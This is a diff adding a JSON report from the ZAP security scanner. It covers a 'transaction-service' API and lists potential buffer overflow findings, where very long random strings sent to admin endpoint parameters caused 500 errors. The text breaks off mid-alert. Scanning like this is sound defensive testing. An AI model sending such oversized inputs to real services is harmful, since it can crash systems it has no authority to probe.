@@ -1,0 +1,2193 @@
+{
+	"@programName": "ZAP",
+	"@version": "2.17.0",
+	"@generated": "Sun, 5 Apr 2026 12:13:51",
+	"created": "2026-04-05T12:13:51.580710946Z",
+	"insights":[
+		{
+			"level": "Low",
+			"reason": "Exceeded High",
+			"site": "http://transaction-service:8080",
+			"key": "insight.code.5xx",
+			"description": "Percentage of responses with status code 5xx",
+			"statistic": "61"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://transaction-service:8080",
+			"key": "insight.code.2xx",
+			"description": "Percentage of responses with status code 2xx",
+			"statistic": "30"
+		},
+		{
+			"level": "Info",
+			"reason": "Exceeded Low",
+			"site": "http://transaction-service:8080",
+			"key": "insight.code.4xx",
+			"description": "Percentage of responses with status code 4xx",
+			"statistic": "8"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://transaction-service:8080",
+			"key": "insight.endpoint.ctype.application/json",
+			"description": "Percentage of endpoints with content type application/json",
+			"statistic": "98"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://transaction-service:8080",
+			"key": "insight.endpoint.method.DELETE",
+			"description": "Percentage of endpoints with method DELETE",
+			"statistic": "2"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://transaction-service:8080",
+			"key": "insight.endpoint.method.GET",
+			"description": "Percentage of endpoints with method GET",
+			"statistic": "21"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://transaction-service:8080",
+			"key": "insight.endpoint.method.POST",
+			"description": "Percentage of endpoints with method POST",
+			"statistic": "75"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://transaction-service:8080",
+			"key": "insight.endpoint.total",
+			"description": "Count of total endpoints",
+			"statistic": "166"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://transaction-service:8080",
+			"key": "insight.response.slow",
+			"description": "Percentage of slow responses",
+			"statistic": "4"
+		}
+	],
+	"site":[ 
+		{
+			"@name": "http://transaction-service:8080",
+			"@host": "transaction-service",
+			"@port": "8080",
+			"@ssl": "false",
+			"alerts": [ 
+				{
+					"pluginid": "30001",
+					"alertRef": "30001",
+					"alert": "Buffer Overflow",
+					"name": "Buffer Overflow",
+					"riskcode": "2",
+					"confidence": "2",
+					"riskdesc": "Medium (Medium)",
+					"desc": "<p>Buffer overflow errors are characterized by the overwriting of memory spaces of the background web process, which should have never been modified intentionally or unintentionally. Overwriting values of the IP (Instruction Pointer), BP (Base Pointer) and other registers causes exceptions, segmentation faults, and other process errors to occur. Usually these errors end execution of the application in an unexpected way.</p>",
+					"instances":[ 
+						{
+							"id": "2170",
+							"uri": "http://transaction-service:8080/api/v1/transactions/admin?limit=50&cursor=cursor",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/admin (cursor,limit)",
+							"method": "GET",
+							"param": "limit",
+							"attack": "BYKaIfjgEUAMkDCASNHUqHMCUWLjhdvKOaWameRDXcKNHpqnDnqjtELyIgoVxBSDcjuUKACbbgZyEIpkCrhoQuwjijGjbuCcACgqBeYdUxdlkAjZwWhgbfXIIMWKOkjgOSjcWdIJfGhLMOAMmxrlNevFZtPIgsUBqxmOBanZmbScRvyZrkHqvYZijoiJYvaYAELFTtyDaioofRYhUlbXuYwtrFGOicJbOnqhWMWqwhQCqIPlFIuxLhIqwqGnqNiQQGMVpUXvGTAvnQuRKXvePAUqXgKDtBxYGlYllVguqCcEkfMWGcriVwCTtyhXFRQgNKbiqvRfdCoKYnwLokxufoNDrBgGMpakHwDTJZivOkuswVUXgfYdtABZkysAONFxUvqeISWsrCcKytBVKqaODDSRIZobXRNcZIGhpfHeHWLkbSwEqlOIBWXILYWZkXwhyuWZOxtuPdVfxRqdjZRBoVTfFrYmyJBLKYAptJyprfidIGuLLgBDHIFYCExCOHsJDuJTbgTfeYmmdrhSqCSkTsRoHoreuHmaAXGhbRhBWoWCHyicAocLFrrWlPnFwJCQJPmPqNsPJiZCDAhtoSToNMcqGhZExtknDsZIIwACqrZWvsrhvDaItBicXvBOcrmlNlMAMueJMbYAQKANMIbpDbkcBSuUAiCXyMyaQiDLICCOHOTuwIpHXsfaFYubNYtLfNyVkiDuNwwYvNviJjHVRXsFVibACLJQphbXkAnTvaCJlmWSPvXXZhVOuCBVGYmjdTZHQSsYmBoKHPaWeGTxYmSbitRZBLsBgngxlaiRnVBdEoYgIrTvPXlcrWZOejOWmJoudlDYsiRXKpGAFhPGUWMyMaQVHUjEJrNXEibpqaajiuTvfwZfaHQrYCrRuKQUCpSZiIixaliFxyTnnPyEdEVOXxniARuegyROcbepqcKixmUKbCZCylUbyWwMaYQTYevaodGcOMKvVbHgWNPUZBBuBbbeEJgTdpqSxyrrLmqHSNSJNutnJCadLWLnxEeiekVVKukFkpfCGpxSLMNgAIQqNcfnsLbSWOPoBgeobcFBwyNFjBUrdDOFiuprAbaeHqloGQlOhOsmULnpudIROMTBeGvIasSchnMyPjAgFsQrZZJHkdplhQawyIYtDDvmHHRRgcoqGIuItnBkGOfGpyOsImieNrELtBTptZInrfmlYDdSJhYSXZqfXFbkAtXimMxjvxoCLtnMUceUHqjifgIdsYgIBGoTAvRRWATQhYGVrVfJrWwaJiLXLrNlDSrenfmJpIfXvwtTrSURYfBaPvRCGoWpMYOICQVXyraZiuhUpcReGfkOgfLCucMktNfvJWvOQEKBhTdLZaTrwUXhCBPgewGYGdedAFWjVLxASvxSPdSwTiumKYNcywglsYKigwldyeqwMftoxHdspcajupoRAuMYTuimJGWltPrRQvXqtEtiatVqUbSNTbOJsmXlSYRPhygdREvbqpcbfytqRViKlOivpDVHGxndXXobtJwfomsjNXTJGhVugbiQkaZrupcaOMEEnBasvgDCueBQZMMxfDCFyBvULGPRBjYTXHhwXxBMAfhVSTDvOEFjivNmfkrOxHFQMNiAFiPBpNuEDoAxAVqXWXOArVLvhhdkbpXiFIGtqyqOPdZCyuvMpJcxXZDRgikdqPZSsCibLThMMirTJZNyvyToAwlbXupHHXTsJNPJjqlmKKspOvGieGEqxWvFGyJXOEsTZiKyjsWtlULEOQyXPAVXtFFPMfljwSacsTFspgtCQovNEdKsNIjtYEsBkdBwEydmyGCRaTYlcDMKlruyKpRTMGGbAdkvVCBJubMfaUiDFbaITcxdJIbRdPVwKKfYudlevqDOWreTYAUPOZMuuKCNMaEgKLWELeahWxjhTsLGaTmkoRLYiCgMLPrDFiIlQVemUxGBUJUxuSOETkunvqbmKoRINRFohqCHILXHFpMMJhqVwYEqZUvJPGCijyYZltMOtybCUAQOPiwZfkROcNSsSSiSWCVyHwTGtyxmNJsAYPjSgqjJbcpFACdSfDAvORRwihIlceQmeCPjXyCJTOXjurOIMHiicIuiTRriRtpj",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "2191",
+							"uri": "http://transaction-service:8080/api/v1/transactions/admin/global-view?type=type&dateFrom=2025-01-01&dateTo=2025-12-31&minAmount=1.2&maxAmount=1.2&limit=500",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/admin\/global-view (dateFrom,dateTo,limit,maxAmount,minAmount,type)",
+							"method": "GET",
+							"param": "dateFrom",
+							"attack": "oETFLkeUFhPYWhyPZeoVEXOxbRSTlbaEDWMZWXvjdgZsqVkwAhFvHtPdoHlymskkLUyXOJkQulIJpUBYCCevvjGnLiWPJOLxKFQvLvFbVwktZOXsmKnDBsdCjIhVqGyleZUIEALVkKllvQhHsudOWQScGYwsJqLSapDHIHpgiCCbQHRpmSuwjWKOAlBHkSgMrFQWMwwlxHWerpUhQDpOJSApJVqoptFYdvfsaZHNoFsdxTDsIyEuNAFtDyINCSbQVXDCNITHDfpgZuipJFFinXhSVTvTpjFGvBcrahkMheWErvANcSByZDLAySWgaRRdPSwTuqSarLtZySnfCgexbMtLsshnOHSOfacCUHJPhRSLlkXbhnybibntEuLuLaYnlxmxXWWGOhFFmSrVMDEnIpoSYqMBqDTGQAVNsDAMyUWFJPylGjqZwJXOuZcLZgNYEbDXXYYwJpsSlMcWlGtjbnoNBOQPCWDQtYyvRUqsuwmdrLnINwxNwncEWmdfoHFUhrYBXDsnSMbbXtKGRIhXZKsKWHbHsFHxBdOqQIUgVkGhMacOQDlCcVdIktGSpoqMnCcyrcthkRWcSfxKJxiqUNhNQWTeArQUPgeJeKRvYRSKIjTpAIOLQGjhNJellJEJEFynmOCfwmoZrCnUjvoMOjkJmsQZwlSgGCdcBtnqVqAhuhBPaEZCSaaaxKpuiDExuDWadBSQcBdNSTuMpYvYWSTIydfKAKyfZZSnwEXHnFjcMcbxDqhScOGLuVUypkMFEuUlFjQDNXFRNjivcYmILhSZKVEAojPsyKSuAjaUrFHCpQeBcrbiROPksntJQRMSjBMYeVJWjnWddUuoUualSgrkSmpKGxCkxdySSeHoZAFlYixpQBKHccedNVNMmkOTvbGRNcuOrIbIsuiNIBmQeLNcgdFEtNDtGiaQchwdsSMQTgtGeeaDoqRntbKEZgyJNtffAAMDXAKLdLxIIRjKHnHpEIYlRZjMRLXRWOOXvccjDuNKIrmugOMIfUYtVdEBwjVtlkPgLHEmGneuHbvBiLMUYoEWjkaaOnYWZUqQDMfHYTGjAvbafJljvfYDoWiixfYKJRrEFxlrAAMuoXXPtdkBMitajgymDNwCdHTZjJELboVqQUfCMTYwmKjuqZjLjlbIBIgnYliBoMYoZiNZemRlbCiTAWTwNYEPOVjrWxwDSfLQVAEkkoeioJvRNxBIdrmUNTOJkSJlCfWciUMqRnuEVYcPOdCspnTtLaYDaUNxYQryaIEbYShbsCgdpLvJHsGAmoFRJGowryiNdDyHBMeneGHtwmfOtJnyDrsHCDexFwjkJuAAgMAFONvuPAsjeAIPnTaEFNjTGEqOcGOEbvxVOmSSplgGCTRdpumLkEcxeTWcjjrXmLXrwkUTPwGgGEbNYeeabWxxNhHAauZIvZJpEJUaWpSEFmEdVIderAoJDQBCfKuPFqnvDCfbEBXOlxtgoYBxJFdtaxJIVqjaAIcIXFPwCNNrcgeTQWoIxOZksHUxTqZSVWxRhaLJJROgHDiIHuGnNbPCbbjnXWEHNCBjfZXRvVDIErrEERRqcbbhFdvjEFiDrnLahdMTsDXgyMUPkNpdXoYdhCSZiemQLHLleWuWIkZBfvmBkHrirMyYjbHOSBHcFksaxTJiqCaAIxZYfWYqJRfGKPwwTDDDZAovrdRuFjhVQNDvkvfaxkQkggcQrtiRKEGYmoCPoHQBsqdLYyeDIvAqjtRZSJlKVpuoUJqcATjKJMEqTbmfDAdcPQBhbfyxerFxPWgskwMkyXReGCXEyqDFihpRBntkVUeWxipTqgsgXJFoiWjrlVTHWoHCfYfVYNOmayhXCEixxDknGgvwtVbmNDSaYGKGgiqKJsHXbIZjuLqqmlpAMCOonZaUdmeapFOJgNUKBvYNtnQTFuqDsjsKiHgiqaIuipvhsfEVqyObIfaZFWFqqMrCyaXUPiJnAUeXOYNCYFrYJWvKOwlUjotRTOVCHFIaKvMJZEeLexGLkUWCXrJQkaBvXyEaKhssEsjxRqwBObEeRICaYdcfxJDooDCOYZCjjTWVijqpHkWljvbTcongQrByZgAfZxoe",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "2193",
+							"uri": "http://transaction-service:8080/api/v1/transactions/admin/global-view?type=type&dateFrom=2025-01-01&dateTo=2025-12-31&minAmount=1.2&maxAmount=1.2&limit=500",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/admin\/global-view (dateFrom,dateTo,limit,maxAmount,minAmount,type)",
+							"method": "GET",
+							"param": "dateTo",
+							"attack": "PBjnUNrVTflGmVbDPpufqgFgwqPxMDAHxSMIxjlfrLgSRTDCAPZTuuDrxmysulHueWtsrFiICwWGONqcLbuWrQXMUsjiLCTBKTgIbutcKNASjcdnoAsFkRSnMSyxDjktuPcIcShYWuLbpHFnkihUVNUlASTddvqQhRGQYyrQlFkshmioRHnKqaQKFExXGipyKSVHAbHefHqvKuMABiieLcYakpJQYoZurQVROMoXXsRfxkCufLDiGjdvDIZuGYRkNxMNLqFxtBYWJWxlUPxWDxjJBAPygaGYpRHQDrvAFTCIxwIZEINHUGJCBwxOmvbxrWHXtSJVSckrkiEDbLAOCtrNLTwgmLMZjEZtfupZqdcNUEsejnlMvIVZJkhwbhFxFkGfctMpTLOvoSspGvEpTnLUkXNMkxRUvdwfrNbVDYoVlNjjrcHQWqTIQCkbflEnuursDEOXyspjMmNIHhMMVOluMYfFtlDCUKTEeiLKNLWOpwLjDqYANfasVHISMHEYtIgITRWCNbuspJJPDRiLRXYXRABJwjCtgsNMZydhlxiLBHKonSOSSXvUZlXCEOUvDsJpseWTRfRJJrIWkgJwCvsFufYRtVYcKtPxnepjGxGjXePfsglRqNrXTfMOsnCJSgrPVQmvpLEaisjYZCxdICKUbJqLNnWtmSZAowQFcrncrVGxwLwMOfmsQrsJgeRtoetKQLdCcAjbmYfuBdlRAoFhuWTDquXMHCeeufAlpxpeYhdmaLfZXMEGXuKrDBQShtQnlGsFrgdeuFCRFirivKsWGKeqxKZrtctqLgPTELORQjrTyFeewRINhKheQinWMfMeAqIvNfQxetIIGQlGTpDBiGDlSWFUpUtVylYZOvoymwmqeibbsXCqQKGGiOCtcjLVxwGBHqWUngxuIgPgVWIuoNgvYwZtWEdOScJywfFatyhvNUIKpsTnDTTqMWltIhJAqekEKtdJcPEJNOjnTAemNiJCPRiTwgkxPYhAFIjqgVsLPWBChUooJRmkCmclBhASBXkjmHwyyoiSLtAtypxOBoSIqxJTgBZufOjQinQNcySAcVPqSyrcOyWFkbkGFJZWlZKTpACoDKnwtpGsrRtJcWcUSfOpfgHoetMTpdBSTZLDNZNHfBLASrlNatfkKQSBSZtqvwgjLxblIGKllZXafkFxjYJMZAlsGOGYEfeJCXDsIFEFsHqoyMLYgMTKowUQfUZkXIhwpmYkScxYiwkVdthYHiwlmTJHDLalAHZcmFSPSKTGnEeVxJwJIBgmgQsZfkSnEyVCCugxyIGmYANqOelWFHagQLuyAfoqNwUNLPMIFUHhwRiNwNCclimPBDUUtyTuLMOspQoJgbmvipKHNnUWLaTEPhxuTdxhTAKWmtChmdQKMBxrgqKgCjIlaEdSjUSZQIZfIdJKSlYhZEpRvDfKJwwAcYCOneyoLQQUFiBlpAPDUbstUbshpAQVjBKEwPlGPdOUFhNtpKDcLcnKbMmntxIojChDnqBHiKepkPMpuKUsypPEkgqPXyuZeVUpcrHagLctxLxOuvyPiAsQZkrZiIOMNApxMnlAonZPRsMQZeSCnJpSOwtbgsxCJDdksKgtSiSBkvTjLwGdyOfutNfGjPCqVXSfArcknoAkuidyeISfvgHmCtcWOkZPaXYONxJSOpvCiYgUxOJTIuGrTaOOBPSUQVObilrySrVwcbhGagqwXGMZMTVcLQnmAJBNoqLOmWRUCGNhhEDuVYOJVbeXlldYWeJKuvOdrAWcJvcAVoeTQrPnALuhckgmhkXjVanujfLjRSRLssrMWavbwskDysIxoBWvsxHYyohpFiMMBLTLYHHQAyOJpAewftIVnrgcoBiFJIaXgYcckTpPLcHXMgmHZYgdSyIuEZcquuHFjVnpmFLefJqXFpUFjqOYSUxAdDuhuelUlTlnKSrNPQbQYLXFiVyegZcdmcgaeBSuijAJilairEmrovNfnCcRGnYgqYfrYdahoXQnnagHjLNjpwgUxpZRLIsTItsdZEfklhPLfixmWbanNhhSKiInqCDmuiPhBmitkxMrpVbjSugcauUHgoUjDrmAFNNxujvMKFug",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "2199",
+							"uri": "http://transaction-service:8080/api/v1/transactions/admin/global-view?type=type&dateFrom=2025-01-01&dateTo=2025-12-31&minAmount=1.2&maxAmount=1.2&limit=500",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/admin\/global-view (dateFrom,dateTo,limit,maxAmount,minAmount,type)",
+							"method": "GET",
+							"param": "limit",
+							"attack": "vgqhdbdbfQKHJNtndXLIBeuDRiAwiQhswpOMkZKpGSjEEXYewYONlDGHkiJhextqBAhVDWfRtEPKUJBrMLNVZpMZOIOSKqHoxpgIPqrluPZHrdJFDdBFBTduqRLrSPwWWDGbealyOnyNFsBWqPbGqDbCTiuqjwxRfScrgZRNhoFwxoYIIJnOFkhsDIPbadedZgFcUCYQeXfXHyOrbEgsyhTHbwZQcYPphbDVwipQchaMBMiGkIBvTvGqJNOTCgWQKVvGpypCVQGSVQDTIuSJqgOawNygMvQOnIsNmutSCOEDjPCdQmsXOvdLjtRBsNYApYQqBuHGfZBnuhiCJGgdgkcuAijSbnTFULZisgIiPaQrklFMrDVsWVTOByHNfHfrKHIQvObswQShwlWZgtvrZqJJVaYPcvfDPFmdRkxlJibDjYWBTfXJbioXqMOgPywIIUUsjjQGmdPnZXHOSWioRDxfPeumwjBAbDUwADfevunfXqiosOCMaNbsBGSZBUpqsBjxMPUDLtymoeHtTNlNreePECGgNcuWNEcapMmoNUUqRJPDiVLVGNhFuEDMAwSLkQUsdKaiZFnqSyfSGiaFcwBRrsXhxLLhSSCOSpduDNWoGGpqPdmHPQbMKIDAQEteSBBblbyEBpBkxxZtlktIjXkTPMdaxKBlFuAveMyRWkewcELMeTIcfADWyuQrdrxetHStngeLNlNpFBmtqibJTSlENyRqfmdRAbAjpAFtHbfkfLheQXlXNQhGhSfNSVMDlkjguBHMAiIZevlmKCDlctntycEPFaTxfxsrlgrZltLcUSCiOiEdamdJOundHXdjRYhIuSrRTpivkvdbuQdMywttiCwnAoUCSNDoeEFePEBudfCJYHlFvBRFcQfLJyunmIcPAFHXNutFAXNNkRatDLgieAYFfWiyujTBDLQSbiyLoovRHfwpMkJpVnZsuBaUdFyoMRabfGgsBjYbiuDgxbaAgXDRxgNqSpSElRgYggkdgabMZRNXVaJuRISrSSWuDlpHRuVCgPivTDjmMEoKHhBRUTkSQWxMhsaTOCVHHorXYtCQSpTiIiQFYOmpUnjRuEDTqtoUckjNZaTEwMCQvBvfFadRegqPhhQJAYLeLRnwMZMcAbiQsFRBekZuHVkkRnkEUhCOSGNgWrObdxtdHbfrFemAtIsMEdFmmZXtMwHDbGCQBvfwgdNPuPwOIRVEEOKcayLTZKYMsUHauXRjWEJbsvUFoOXJQodIfFLHIWTRmrcpvHdgFGoHxTofHHTqXFSeOxCHGyWAUJZjeUGsGSoiPplKgfuMgcspvgkIZpxuJJcTAiLHUHWgGZIxSVkRfBAnwBOxNqXFyyXQIPMgWLmDlgnDrILpbuDvCJvjTLdCdKUnCeDcLTQFAseoNMQbAdKMBNbNKTSfDRMVeCpliCCcchJGUgXquKgYHQpXUrFSGuxwSNmFLMNxPKFcLECnaRicJYXvPeDOYEKAMtPcJRAjXOPcnqkxLtkfnxlcmPrRlKiUoCdcjmyPyxoMqNABoYoEqjXqxUQhmFCmsikCUAFtjJmmkpNBSPOceiahsBTemHLtUuVbAAeYsfXwikwNJOJJdHhyupxYuKZYoWsJyHYtrqCvRZhSUGaaPixNfJbksLxGMUEMsLUbKEWwMTYcBrLsbDTHqbhkUbTCyKfiryWxCsIHhbCGvobYCPyhQdgovwOwWKlZdVkhOyTsCkhKBwumyUHbvVQupRvBfGHTvBBwLbfXjsqqPydhsQDietFdSPEgGHQxafqTuFJopIHSwJsbouoIPofIBJbHpIHCnDKWgKQwvCpxDBxoUVnktpjoPKmXXYTEVMblioEaJnQrgEGxntcFfRTNsjKGFpkMicAOyYrywIcXZuGfakfjlAWpWDYRYMjQJBTwGVGjNfHppJDDatnEtKVtLqlFoyoIigTEJVMVgsLmKvCpfRXnJSNmUrXkUGZTrhhmRwOFZoHbHmAsnQidJrTbgBtJwEVLYxjmROYpCkblQFXIKLumQlkImAIbibliXoDaEFuMfHfyXsjyDZfDEWcjUFkayMIppyGINFaLncyWZObXALWNYBUgucYMLfeV",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "2197",
+							"uri": "http://transaction-service:8080/api/v1/transactions/admin/global-view?type=type&dateFrom=2025-01-01&dateTo=2025-12-31&minAmount=1.2&maxAmount=1.2&limit=500",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/admin\/global-view (dateFrom,dateTo,limit,maxAmount,minAmount,type)",
+							"method": "GET",
+							"param": "maxAmount",
+							"attack": "fjpvDZrXFMojoaADpFVTaOhTANjmOKACYeFTfQQwDxEfNgXrcGTCQcIvsTkAqBdJPpiMkTttKSlfsDOTGHyvyNjfNsarxwSQbwduNIWUmVVMxsZbJPlperRvZoRVJcuKSCQdjickDLLySgxCBAEjmBWGgqmhWYVNnKFKupsBFUYFeQLtoKpCppDPSRSpqHsWUZrGXbIKFqCZwJYXMXgdjoNDmieLYjSofVmyQnjObyRpsAKyYTonmabNJeUVpmfytbEuPfpjHifNJDfQdVdXSItHEkWwTKwuymNGkWAfaGcgJobILvpDUmXFgMoNkNbVuLrQuTYoPcNTQXdSmyENGoCaLCuESiEkYnicpujNTvXEYyoaWTWKMliyTpfNvtTUydyqeigsMdPqKoyTiNAnSSwqidIJwchXeDINvQsAGNNeDkQQDtJCUAABwHWHifUMHCcGkbcQYhCxiBaEwEOOpqfsgpCYeeYmTlsrkjFPmwyAbaqnJSUSBWdBJbTwXhacldACTxgkCCIqjvKAZiAehCiTjQHoxgrKbbQNTAhjRFEFcINIaOmwoPCRxLQimRYZBVFnBmvarFByQAOlqCmNcESiNQvQKHNekVutKxwyKdUZotsKBQHHflmUelZdPeUmyECIseBuPJWbytVBNZvBTXmbMWNLepwUktEPFXSjlOYgJTMhlBbTITEXQxuixoMnCwVWeXHAcKqbTBeLSHKtMppqpEGPXmfmfyZBnPnfNJJEcgYPhcCtiVOnsgocFooQfBkZMNeCntAIsGHidQlsdifIMKdnFCbmgAtaPvLGCSwTjnQbqmItbfWlqpURgbKOIDyeGBfyZLcRhIxXrMJUDGabIijjQaWWICvcOnxkkRFpgcxFfiJNecKdRQWMVkmLMLjBrJJwyqPaLIZgYhkUXFOuIHRppbMnIKGBVvjnIKbQCKhbUclDIlbJGTGtGmaHhiiEQTjlBFIFXDBFjDsbLoLdPgaVmAkcdnNksNwaiINPrNLNavlMsDlxglVMheOfnEPGdrJVtQbfPykGxdRbPdRciJaqPLcYNQXRXytCxITAPrRlrlGIRoRtwgjurSQtGdGvbEfxbLZEgrVrmDoiSXBfQfJCygKocDoXnRyJDBJQtlfmRdXPpQRsuLtVgywDjUtQYApAkIVREAnbfywWDNgjQJZIyatlNtVFJNNrWkYVqijTpXGYcHGPGOKbJexjiucNHfnseecySsdkdbAccbyEhhxBdFdOLJCIdVihEDdmJGApNGITVFKvPPfNtugPvIUWQnxrWqfKEeoYCGCxvlPaKZpPXBSpehRhhZLKfhlMBtaefTKsdgnNTgOOPkujIaiFWSbUcmCZqmBsdiXEkGHjBdeAxMPAUnNnFrtHIKBKwBukTGTsKrujooVGkxHyFrpcqQTdNFFVNOQDkGJxXyBqHnIloSmxJDdMSAUbNPAMeKPwVdKMnOgcOOmeQGmdmaLiFFYuGCnoFSqdtUZVGbwTbejGxmUQeClrinNhVaDdhbLqRkplYrNBvSepoZAZQIFKtnasThEXFPChhQAFGwCepgQirRPfBtPxGkDAbJqXXlGRlasJvcYpYqMNIFpaECbDkPkPKwXdHaqNXcPgtMwIGdMntQBVYvyKnSgqDrBOtNuWqKalhjIEWBDINIFnuGPwgVMbbwQWAhSGEQWYTfkgsbjxQIiMdHrbnlncSUTUtNFBpoBnVNliRJIIJAaRONFqbwDWCGNkuqfhKkwVxvnMwkWIWcUFlcKhcckOOaNBZFfMmHBKEwlhTwCqEboJWlPaKKCOhYGmFdSUTpKaSEJnTKXAPPhBxMTeilJdCQflXhPyPWGpiPQoriIRtdCeaBlmddvWrGAfagHQkGnFGVKqTWQnLDICTKTnBaAAReqkGSujjteTwupWCZshMdWHVLZutkpWvpcqMZmXAavbIlgZlWKgTiRqpsuSSakykYjWcAgSGHJunwXpHcybHBCPcYSgIXelVGBtYXRguXOpwJxFQwlNpHLhOHdNjPTVqjnishmCUWSBlCNIfIJhbxGkUaYjamOsxUvWtTyCHjrNdgxHyQjFlonYkbZoZEsTGdmQKPdKpJDp",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "2195",
+							"uri": "http://transaction-service:8080/api/v1/transactions/admin/global-view?type=type&dateFrom=2025-01-01&dateTo=2025-12-31&minAmount=1.2&maxAmount=1.2&limit=500",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/admin\/global-view (dateFrom,dateTo,limit,maxAmount,minAmount,type)",
+							"method": "GET",
+							"param": "minAmount",
+							"attack": "hKNTVnqkMYidDHfeScwAAmfsKDahbZHuFqmVdLRWgByOdxQdpNLJAGjEudHBtjeZVSDUoAGpuaugoAtVuspMvpASHhaFauoaCBKilHGXvIByOkqMcnDBWXlaogkHrLotJGlaqBonUcPoJhSNIPiwfSYfqjNMnMGCrTQediTDlluFEpHJTqpCRrqMPfTDXTCEZawoHlYQvZFRibCshIrABmEovWCoASMNdYgWZXShGFgWoHRhsqZXIgyQdfFaXYAKQRGCWPpqbFrQJROqeZXewaxubRvoYGblZOSUoBKfIBxHTQOUPFmOBNDOPEYMTPZdRBVjvYBmsaNSxIMENvZCYnuKaAiWnDiisEMSlAqTNHCSeIPCHtIXYmpMIXMnBKZdtCJwcnEYyyquMGhgspofRoeOkPAhpcjKlrAPwdxAyiYxfYeMtqCZapspWqGXYyDMaISNiCntPxmZmaQoqqoXPdURtYXdcOgBMXyXPpMwDuosndahfdpGnCwAqoMWbHiUBaHCNQUHZrCSmBxaLuxGeLvswpDrqkawZZWyVqxQADuFaeygqgDFIvIsFZSZvRdmEpxKrxfequWpbguCntWeINHSJwxLAIlLWctvYsRnVEhMLrWpqtRacwlHtuNEnIdIvxgPrEAeZgEcvOSswhAOcAqFFUipxyqIXJUbYLAhRfUSsvkCQqSpoNJnggXbmViPxgTUvyLFUpInvWuomiqBKtaiFysitsxBHHDFjROAqNiVSGURIGuihNrvVAAZAvHtZmHEIVuVEDSEYpemcRXsFhKuwGTLXMSrkjFbDGQFmqHrZfMxMCuMFwMjbJWLUUucKOmrxHpDdiloRByXmecYDbjEWmYRpbjmYnDcZKLiTmqNvjcpVxZPYjuqAxHjhlPUPyWyBeDFcTwIanXHmwtaMAUMKUHRtUMtZbcTIASJNdxDpMMvyjwPEfblWEphVShCHIwLYFxGTVmRvXMDqLUDSNqnlMYDaNTUcqwKJfxAZaWnIkhdJyVuqSLRMKeNgxYoFqNuGfRMgLsIKeRiGqODFNebmvnyekSpRkdkwxGpVUwYCcWelaMIxXZcaqJSHMOmLbdBZaQTqyROhfEnfYUELacDoccMCxbrRJBOfSlCInSleceVZouKWSRPGxtHcgqQPBthhGXivHadAbZhUoEWdZHIEcehvEJuLAWcUdxHDwaksZvVpYDjLJUTFoBiddvrihGxSBiXFdRVRwSsGtvjRQkWKGkrQRGuGnIsueymflRvPvIGxCUrUhacqEFWKkPMWXwBXMwkfHVntmgHRCJxVocCSSoLPvPDXMAwYsiePgJJUYPvLSgXmoAPWHatyfVVtAMneAiiaUqkTQVConXpLFJNYONNGJepBZsuDonaDGgUCMatJxGAOSVIRlLjFkBpaJqAmDSywJYZIDdZhNlNaAFLQgNtrrPtSMwRGMCHkkrCvsRtHHcKTZifgRwTDRECvGQUXJpXWTtwXabtQgvQYZJRYQEVSGhSaQaZCCJNVleqNOivlUgKtHxfeieiySrTtpbcMNcFilbomRhoQPLSdHiSVkuYUKbbHxhVhJEaZgNBrYnQXAuuthnitixiUOdLVsTgsbFsrwZPnIvNkTTlRlDhKrpvaTwHnmYGEIrxcPQnliJlBBcRVMvcXVZgayVsqKbwJGkLcwFsVUADPiDAehqFPyVtsflGQUEpZAcULVsoAOIqCPjBTAItOhxmRojEfIQJpubRAxVVFrYXUJSYCALFmCusNlZQRdHcxQpuooGCtYTDmyqpXGRTtjFWqBnrGZcAhlLaSTywFQNqEqkLxjkHDmqgiTVqClxrAdNQJPIYRKXmZJOjmjnmgpWUCvuOrJgkTxwDlemtFATxgttKRreidbRXOQTSfaolTvlnnPySXmRdoUTjYTGqvRbKglvWHcYFncIvHpPodhiCEFoncvxWPvtyVYawPdcMRUBxoLrpxDcqjkFhVMwwXWyJbwbyGLbBwpbDNCMgRoIxsaVelFHsMbIZnnFXmMfYeAkYvyYRgIsDJnOMRfcBfqikyvdIFdvKbVrTxHaQXcrmqFvYxvEvMENklPBuFnfPIQtnAJPiEPoyfElo",
+							"evidence": "Connection: close",
+							"otherinfo": "Potential Buffer Overflow. The script closed the connection and threw a 500 Internal Server Error."
+						},
+						{
+							"id": "2181",
+							"uri": "http://transaction-service:8080/api/v1/transactions/global-view?clientId=zap-client-20260405201221&type=type&dateFrom=2025-01-01&dateTo=2025-12-31&minAmount=1.2&maxAmount=1.2&limit=500",
+							"nodeName": "http:\/\/transaction-service:8080\/api\/v1\/transactions\/global-view (clientId,dateFrom,dateTo,limit,maxAmount,minAmount,type)",
+							"method": "GET",
+							"param": "dateFrom",
